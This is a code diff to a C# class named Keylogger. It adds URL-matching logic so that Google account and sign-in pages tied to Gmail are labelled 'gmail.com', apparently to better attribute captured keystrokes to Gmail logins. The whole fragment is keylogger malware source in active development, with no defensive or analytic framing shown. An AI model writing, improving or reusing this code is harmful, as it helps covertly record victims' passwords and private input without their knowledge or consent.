@@ -766,6 +766,15 @@ public sealed class Keylogger : IDisposable
         if (host.StartsWith("www.", StringComparison.Ordinal))
             host = host[4..];
 
+        var decodedQuery = Uri.UnescapeDataString(uri.Query);
+        if ((host == "accounts.google.com" || host == "myaccount.google.com")
+            && decodedQuery.Contains("mail.google.com", StringComparison.OrdinalIgnoreCase))
+        {
+            return "gmail.com";
+        }
+        if (host == "google.com" && uri.AbsolutePath.Contains("gmail", StringComparison.OrdinalIgnoreCase))
+            return "gmail.com";
+
         return host switch
         {
             "mail.google.com" or "gmail.com" => "gmail.com",
